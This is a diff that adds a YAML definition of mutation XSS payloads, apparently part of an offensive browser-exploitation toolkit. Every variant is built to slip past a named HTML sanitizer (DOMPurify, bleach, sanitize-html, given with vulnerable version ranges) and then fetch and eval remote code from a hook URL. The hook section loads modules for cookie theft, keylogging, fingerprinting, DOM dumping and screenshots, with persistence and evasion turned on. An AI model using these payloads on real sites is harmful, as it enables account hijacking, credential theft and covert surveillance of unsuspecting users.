@@ -1,0 +1,89 @@
+name: Mutation XSS
+description: Mutation XSS (mXSS) payloads that bypass HTML sanitizers via browser parsing quirks
+type: xss_mutation
+version: "1.0"
+
+payload:
+  variants:
+    - name: noscript_bypass
+      code: '<noscript><p title="</noscript><img src=x onerror=fetch(''{hook_url}'').then(r=>r.text()).then(eval)>">'
+      target_sanitizer: [dompurify, generic]
+      context: [html_body]
+      stealth: high
+
+    - name: namespace_confusion
+      code: '<math><mtext><table><mglyph><style><!--</style><img title="--><img src=x onerror=fetch(''{hook_url}'').then(r=>r.text()).then(eval)>">'
+      target_sanitizer: [dompurify, bleach]
+      context: [html_body]
+      stealth: high
+
+    - name: svg_foreignobject
+      code: '<svg><foreignObject><div><style></style><img src=x onerror="fetch(''{hook_url}'').then(r=>r.text()).then(eval)"></div></foreignObject></svg>'
+      target_sanitizer: [dompurify, generic]
+      context: [html_body]
+      stealth: high
+
+    - name: svg_use_redirect
+      code: '<svg><use href="data:image/svg+xml,<svg id=''x'' xmlns=''http://www.w3.org/2000/svg'' xmlns:xlink=''http://www.w3.org/1999/xlink''><a xlink:href=''javascript:fetch(`{hook_url}`).then(r=>r.text()).then(eval)''><rect width=''100'' height=''100''/></a></svg>#x"></use></svg>'
+      target_sanitizer: [generic]
+      context: [html_body]
+      stealth: medium
+
+    - name: math_annotation
+      code: '<math><annotation-xml encoding="text/html"><img src=x onerror="fetch(''{hook_url}'').then(r=>r.text()).then(eval)"></annotation-xml></math>'
+      target_sanitizer: [dompurify, bleach]
+      context: [html_body]
+      stealth: high
+
+    - name: table_mutation
+      code: '<table><colgroup><col style="x:expression(fetch(''{hook_url}'').then(r=>r.text()).then(eval))"><col style="background:url(javascript:void)">'
+      target_sanitizer: [generic]
+      context: [html_body]
+      stealth: medium
+
+    - name: form_mutation
+      code: '<form><button formaction="javascript:fetch(''{hook_url}'').then(r=>r.text()).then(eval)">Submit</button></form>'
+      target_sanitizer: [bleach, generic]
+      context: [html_body]
+      stealth: medium
+
+    - name: dompurify_337_bypass
+      code: '<div><style><![CDATA[</style><img src=x onerror="fetch(''{hook_url}'').then(r=>r.text()).then(eval)">]]></style></div>'
+      target_sanitizer: [dompurify]
+      context: [html_body]
+      stealth: high
+
+  sanitizer_targets:
+    - name: dompurify
+      versions: ["<2.4.0", "<3.0.6"]
+      notes: "Namespace confusion and noscript parsing diff"
+    - name: bleach
+      versions: ["<6.0"]
+      notes: "Math/SVG namespace handling"
+    - name: html_sanitizer
+      versions: ["*"]
+      notes: "Generic Python sanitizers"
+    - name: sanitize_html
+      versions: ["<2.11"]
+      notes: "Node.js sanitize-html library"
+
+  encoding_chains:
+    - [plain]
+    - [html_entities]
+    - [unicode_escape]
+    - [base64, atob_eval]
+
+hook:
+  auto_modules:
+    - recon/fingerprint
+    - creds/cookie_steal
+    - creds/keylogger
+
+  delayed_modules:
+    - delay: 60
+      module: recon/dom_dump
+    - delay: 120
+      module: spy/screenshot
+
+  persistence: true
+  evasion: true
